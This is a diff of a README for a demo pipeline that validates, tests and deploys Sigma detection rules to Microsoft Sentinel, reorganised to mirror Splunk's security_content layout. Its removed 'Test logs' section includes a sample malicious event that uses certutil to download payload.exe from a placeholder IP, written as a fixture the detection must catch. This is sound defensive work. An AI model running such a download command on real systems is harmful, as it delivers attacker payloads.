@@ -1,138 +1,107 @@
 # Detection-as-Code Demo: Sigma to Microsoft Sentinel
 
-A demo CI/CD pipeline for detection rules. Rules are written once in
-[Sigma](https://sigmahq.io/), validated on every pull request, and deployed to
-Microsoft Sentinel as Scheduled analytics rules when merged to `main`.
+A demo CI/CD pipeline for detection content. Detections are written once in
+[Sigma](https://sigmahq.io/), grouped into analytic stories, validated and
+tested on every pull request, and deployed to Microsoft Sentinel as Scheduled
+analytics rules when merged to `main`.
+
+The repository is laid out like Splunk's
+[security_content](https://github.com/splunk/security_content) project, adapted
+from Splunk to Sigma and Sentinel.
+
+## Repository layout
+
+```
+detections/      Sigma rules, one file per detection, grouped by product
+stories/         Analytic stories: groups of detections for one use case
+deployments/     Schedule and rule settings, applied by story
+tests/           Sample logs, one .jsonl file per detection
+spec/            Specifications each content type is validated against
+spec/logsources/ Fields each log source provides
+bin/             validate.py, test.py, generate.py, deploy.py, simulate_volume.py
+docs/            One page per content type
+package/         Generated output (not committed): KQL, Sentinel payloads, coverage
+.github/         CI and CD workflows, code owners, Dependabot
+.pre-commit-config.yaml   Checks that run before each commit
+```
+
+| Content | Folder | Documentation |
+|---|---|---|
+| Detections | `detections/` | [docs/detections.md](docs/detections.md) |
+| Analytic stories | `stories/` | [docs/stories.md](docs/stories.md) |
+| Deployments | `deployments/` | [docs/deployments.md](docs/deployments.md) |
+| Tests | `tests/` | [docs/tests.md](docs/tests.md) |
+
+A detection names its story in `analytic_story`. A deployment names the story
+it applies to in `tags.analytic_story`. That link is how a schedule reaches a
+detection without being written into it.
+
+## How it maps to security_content
+
+| security_content | Here | Note |
+|---|---|---|
+| `detections/` | `detections/` | Sigma rules instead of Splunk searches |
+| `stories/` | `stories/` | Same purpose and link by story name |
+| `deployments/` | `deployments/` | Sentinel schedule settings instead of cron and alert actions |
+| `tests/` | `tests/` | Sample logs evaluated offline instead of Attack Range |
+| `bin/validate.py`, `bin/generate.py` | `bin/validate.py`, `bin/generate.py` | Same two steps |
+| `spec/`, `docs/` | `spec/`, `docs/` | Same purpose |
+| `package/` | `package/` | Generated KQL and Sentinel payloads instead of a Splunk app; not committed |
+| `.pre-commit-config.yaml` | `.pre-commit-config.yaml` | Same purpose |
+| `.dependabot/` | `.github/dependabot.yml` | Current Dependabot location |
+| `.circleci/` | `.github/workflows/` | GitHub Actions instead of CircleCI |
+| `macros/`, `lookups/`, `baselines/`, `responses/`, `response_tasks/`, `dashboards/` | Not present | No detection here uses them yet. The Sentinel equivalents are saved functions, watchlists and playbooks |
 
 ## How it works
 
 ```
  Pull request ──► Detection CI ──► review + merge ──► Detection CD
-                  lint YAML                           build KQL payloads
+                  lint YAML                           validate, test, generate
                   check Sigma syntax                  (approval gate)
-                  check metadata and naming           live query and volume check
-                  check fields against schema         deploy to Sentinel
-                  test against sample logs            notify on failure
-                  convert to KQL
-                  schedule load + ATT&CK coverage
+                  validate against spec/              live query and volume check
+                  test against sample logs            deploy to Sentinel
+                  generate package/                   notify on failure
 ```
 
 | Stage | Workflow | Trigger | What it does |
 |---|---|---|---|
-| CI | `.github/workflows/ci.yml` | Pull request | Lints, validates metadata and fields, tests each rule against sample logs, converts it to KQL, and attaches the KQL and the ATT&CK coverage report as an artifact |
-| CD build | `.github/workflows/cd.yml` | Push to `main` | Rebuilds the Sentinel payloads from the merged rules |
-| CD deploy | `.github/workflows/cd.yml` | Push to `main`, once enabled | Logs in to Azure with OIDC, optionally runs each query in the workspace to check it and estimate alert volume, then creates or updates each rule |
+| CI | `.github/workflows/ci.yml` | Pull request | Lints, validates, tests, generates the package and attaches it as an artifact |
+| CD build | `.github/workflows/cd.yml` | Push to `main` | Validates, tests and regenerates the package from the merged content |
+| CD deploy | `.github/workflows/cd.yml` | Push to `main`, once enabled | Logs in to Azure with OIDC, optionally runs each query in the workspace, then creates or updates each rule |
 | Notify | `.github/workflows/cd.yml` | CD failure, once enabled | Posts the failed run to Slack |
 
 The deploy job is **skipped by default**, so the demo runs without an Azure
 subscription. Enable it with the steps under [Connect to Sentinel](#connect-to-sentinel).
 
-## Repository layout
-
-```
-rules/windows/            Sigma rules, one file per detection
-tests/windows/            Sample logs, one .jsonl file per rule
-scripts/test_rules.py     Runs each rule against its sample logs
-scripts/sentinel.py       Sigma to KQL conversion and Sentinel payload mapping
-scripts/validate_metadata.py   CI gate for required fields, naming, ATT&CK tags and schedule settings
-scripts/validate_fields.py     CI gate for fields used by rules and test logs
-scripts/report.py         Schedule load, ATT&CK coverage and data source inventory
-scripts/simulate_volume.py     Live query check and alert volume estimate (optional)
-scripts/deploy.py         Dry-run build, or deployment to Sentinel
-schemas/                  Fields each log source provides, one file per log source
-.github/workflows/        CI and CD pipelines
-.github/CODEOWNERS        Required reviewers for rules and pipeline code
-```
-
-## Add a detection
-
-1. Create a branch and add a Sigma file under `rules/`.
-2. Give it a new UUID in `id` (`python -c "import uuid; print(uuid.uuid4())"`).
-   The UUID becomes the Sentinel rule ID, so later edits update the same rule.
-3. Include one ATT&CK tactic tag and one technique tag, for example
-   `attack.execution` and `attack.t1059.001`.
-4. Add a test log at the same path under `tests/` (see [Test logs](#test-logs)).
-5. Optional: add a `sentinel:` block to change the schedule (see [Per-rule settings](#per-rule-settings)).
-6. Open a pull request. CI must pass before merge.
-
-Naming rules checked by CI: file names are lowercase words joined by
-underscores, process-creation rules start with `proc_creation_`, the folder
-under `rules/` matches the rule's `logsource.product`, and titles are unique.
-
-## Per-rule settings
-
-Every rule runs hourly over the last hour unless it says otherwise. To override
-that, add a `sentinel:` block to the Sigma file. All four keys are optional:
-
-```yaml
-sentinel:
-  enabled: true            # false deploys the rule switched off
-  query_frequency: PT15M   # how often the rule runs
-  query_period: PT15M      # how far back each run looks
-  trigger_threshold: 0     # alert when the result count is greater than this
-```
-
-CI enforces Sentinel's scheduling limits: both durations must be between 5
-minutes and 14 days, and the lookback must be at least the frequency. The four
-recovery-inhibition rules (ATT&CK T1490) run every 15 minutes as an example.
-
-## Field schemas
-
-`schemas/` lists the fields each log source provides. `validate_fields.py` fails
-a rule that filters on a field outside its schema, and fails a test log that
-contains one. The second check matters: a misspelled field in a `no_match`
-event would otherwise pass for the wrong reason. To support a new log source,
-add a schema file with its `product`, `category` and `fields`.
-
-## Coverage report
-
-Each CI and CD run writes two files into the `sentinel-rules` artifact and shows
-the first on the run page:
-
-- `coverage.md`: rules per ATT&CK tactic and technique, schedule load (rule
-  count against the 512 enabled-rule workspace limit, query runs per day) and
-  the log sources the rules depend on.
-- `attack_navigator_layer.json`: open it in the
-  [ATT&CK Navigator](https://mitre-attack.github.io/attack-navigator/) for a
-  coverage heat map.
-
-## Test logs
-
-Every rule has a log file with the same name under `tests/`, for example
-`rules/windows/proc_creation_certutil_download.yml` is tested by
-`tests/windows/proc_creation_certutil_download.jsonl`. Each line is one
-process-creation event using Sigma field names (`Image`, `CommandLine`,
-`ParentImage`), which are the Sysmon Event ID 1 field names:
-
-```json
-{"_expect": "match", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil.exe -urlcache -split -f http://198.51.100.23/payload.exe C:\\Users\\Public\\p.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe"}
-{"_expect": "no_match", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil.exe -hashfile C:\\Temp\\setup.msi SHA256", "ParentImage": "C:\\Windows\\explorer.exe"}
-```
-
-- `"_expect": "match"` is malicious activity the rule must detect.
-- `"_expect": "no_match"` is a benign look-alike the rule must ignore, usually
-  the same binary with normal arguments.
-
-CI fails if a rule has no log file, if a log lacks either kind of event, if a
-`match` event is missed, or if a `no_match` event fires. All hosts, users, IP
-addresses and domains in the logs are synthetic.
-
-The tests evaluate the Sigma logic with a small matcher in
-`scripts/test_rules.py`. They prove the rule logic is right; they do not run
-the converted KQL in Sentinel, so field-mapping problems in a real workspace
-still need a check there.
-
 ## Run locally
 
 ```bash
 pip install -r requirements.txt
-yamllint rules/
-sigma check --fail-on-issues -x attacktag -x d3_fendtag rules/
-python scripts/validate_metadata.py
-python scripts/validate_fields.py
-python scripts/test_rules.py
-python scripts/deploy.py --dry-run        # writes build/*.kql and build/*.json
-python scripts/report.py                  # writes build/coverage.md and the Navigator layer
+yamllint detections/ stories/ deployments/ spec/
+sigma check --fail-on-issues -x attacktag -x d3_fendtag detections/
+python bin/validate.py --verbose
+python bin/test.py
+python bin/generate.py --output package
+```
+
+`validate.py` checks required fields, naming, ATT&CK tags, fields used by
+detections and test logs, the links between detections, stories and
+deployments, and the schedule each detection ends up with.
+
+`generate.py` writes one `.kql` and one `.json` (Sentinel payload) per
+detection, plus:
+
+- `coverage.md`: stories, rules per ATT&CK tactic and technique, schedule load
+  and the log sources the detections depend on.
+- `attack_navigator_layer.json`: open it in the
+  [ATT&CK Navigator](https://mitre-attack.github.io/attack-navigator/) for a
+  coverage heat map.
+
+To run the checks automatically before each commit:
+
+```bash
+pip install pre-commit
+pre-commit install
 ```
 
 ## Connect to Sentinel
@@ -155,11 +124,11 @@ REST API specification but has not been run against a live workspace.
 
 Before deploying, the pipeline can run every converted query in the workspace
 over the past days. This catches a query the workspace rejects (KQL error,
-missing table or column) and shows how many alerts each rule would have raised.
+missing table or column) and shows how many alerts each detection would have raised.
 
 1. Add the secret `SENTINEL_WORKSPACE_ID` with the workspace GUID (the
    *Workspace ID* on the Log Analytics workspace overview page).
-2. Optional: set the variable `VOLUME_MAX_PER_DAY` to fail any rule that
+2. Optional: set the variable `VOLUME_MAX_PER_DAY` to fail any detection that
    averages more hits per day than that number. Without it the check only reports.
 3. Optional: set `VOLUME_LOOKBACK_DAYS` (default 7).
 
@@ -177,10 +146,10 @@ CD run then posts a link to the run in that channel.
 | Setting | Where | Default | Purpose |
 |---|---|---|---|
 | `SIGMA_PIPELINE` | Repository variable | `azure_monitor` | `azure_monitor` targets native tables such as `SecurityEvent`; `sentinel_asim` targets ASIM parsers such as `imProcessCreate` |
-| Schedule | `scripts/sentinel.py`, or a rule's `sentinel:` block | Every 1 hour, 1 hour lookback | Default for every rule without its own setting |
-| `VOLUME_MAX_PER_DAY` | Repository variable | Not set (report only) | Fails the live check for a rule above this many hits per day |
+| Schedule | `deployments/` | Every 1 hour, 1 hour lookback | See [docs/deployments.md](docs/deployments.md) |
+| `VOLUME_MAX_PER_DAY` | Repository variable | Not set (report only) | Fails the live check for a detection above this many hits per day |
 | `VOLUME_LOOKBACK_DAYS` | Repository variable | `7` | Days of history the live check searches |
-| API version | `scripts/deploy.py` | `2025-09-01` | Sentinel alert rules API |
+| API version | `bin/deploy.py` | `2025-09-01` | Sentinel alert rules API |
 
 ## Known limits
 
@@ -188,13 +157,14 @@ CD run then posts a link to the run in that channel.
   Sigma rules will need field fixes. CI shows the failure before merge.
 - The `azure_monitor` conversion does not add an `EventID == 4688` filter to
   process-creation rules; add one if the query needs to be narrower.
-- Deleting a rule file does not delete the rule from Sentinel.
-- Package versions in `requirements.txt` are pinned as a set. Newer pySigma
-  releases are incompatible with the Kusto backend.
+- Deleting a detection file does not delete the rule from Sentinel.
+- pySigma, its Kusto backend and sigma-cli are pinned as a set in
+  `requirements.txt`. Newer pySigma releases are incompatible with the Kusto
+  backend, so Dependabot is told to leave those three alone.
 
 ## Controls this pipeline gives you
 
-- **Change record:** Git history shows who changed each rule, who approved it and when it shipped.
+- **Change record:** Git history shows who changed each detection, who approved it and when it shipped.
 - **Segregation of duties:** CODEOWNERS review plus branch protection on `main`.
 - **No stored credentials:** Azure login uses OIDC federation.
 - **Rollback:** revert the commit and the pipeline redeploys the previous version.
